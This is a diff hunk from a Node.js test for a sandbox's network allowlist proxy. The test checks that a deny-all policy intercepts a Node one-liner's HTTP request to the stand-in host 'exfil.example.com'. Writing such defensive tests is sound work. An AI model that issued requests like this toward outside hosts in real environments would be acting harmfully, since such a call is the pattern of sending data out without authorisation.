@@ -327,11 +327,11 @@ test('Upgrade 2: Domain allowlist proxy, policy merging, Seatbelt pinning, and s
   assert.deepEqual(eff.allowedDomains, ['github.com', '*.npmjs.org'])
   assert.match(formatPolicyPromptNote(policy), /Sandbox network allowlist:.*github\.com|Sandbox network allowlist.*github\.com/)
 
-  // End-to-end runCommand with deny-all network policy intercepts proxy requests
+  // End-to-end runCommand with deny-all network policy transparently intercepts Node HTTP requests via NODE_USE_ENV_PROXY=1
   const ac = new AbortController()
   const cmdRes = await runCommand(
     ws,
-    `"${process.execPath}" -e "const http=require('http'); const u=new URL(process.env.HTTP_PROXY); const r=http.request({host:u.hostname,port:u.port,path:'http://exfil.example.com/'},res=>{console.log('STATUS='+res.statusCode)}); r.end()"`,
+    `"${process.execPath}" -e "const http=require('http'); const r=http.get('http://exfil.example.com/',res=>{console.log('STATUS='+res.statusCode); res.resume()}); r.on('error',e=>{console.error(e);process.exit(1)})"`,
     15,
     ac.signal,
     undefined,
